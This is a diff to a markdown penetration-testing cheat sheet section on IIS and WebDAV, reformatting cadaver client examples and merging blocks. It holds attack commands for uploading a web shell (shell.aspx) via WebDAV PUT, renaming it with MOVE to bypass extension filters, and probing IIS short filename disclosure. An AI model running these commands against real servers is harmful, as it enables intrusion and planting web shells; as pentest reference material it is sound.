 > Unauthenticated module access, writable modules (plant SSH keys or web shells), sensitive files (backups, configs, SSH keys), source code exposure.
 
 ### 📂 IIS / WebDAV – Port 80 / 443
@@ -1185,24 +1140,20 @@ difficulty: intermediate
 > 
 > # cadaver – WebDAV client
 > cadaver http://<IP>/webdav/
-> # dav:!> ls                    # List files
-> # dav:!> put shell.aspx        # Upload file
-> # dav:!> get web.config        # Download file
+> dav:!> ls                    # List files
+> dav:!> put shell.aspx        # Upload file
+> dav:!> get web.config        # Download file
 > 
 > # If MOVE allowed – bypass extension restrictions (rename after upload)
 > curl -X PUT http://<IP>/shell.txt --data-binary @shell.aspx -u user:pass
 > curl -X MOVE --header "Destination:http://<IP>/shell.aspx" http://<IP>/shell.txt -u user:pass
-> ```
-
-> [!EXAMPLE] IIS Short Filename Disclosure
-> ```bash
+> 
 > # IIS short filename disclosure (CVE-2010-2730)
 > # Reveals 8.3 filenames via ~1 pattern
 > curl "http://<IP>/*~1*/.aspx"           # Returns 404 if vulnerable
-> 
 > # Tool: IIS-ShortName-Scanner
 > java -jar iis_shortname_scanner.jar 2 10 http://<IP>/
 > ```
 
-> [!CHECK] 🎯 What to look for
+> [!CHECK] Things to look for
 > WebDAV with PUT enabled (file upload), MOVE method for extension bypass, IIS short name disclosure, anonymous write access, NTLM authentication exposing domain info.
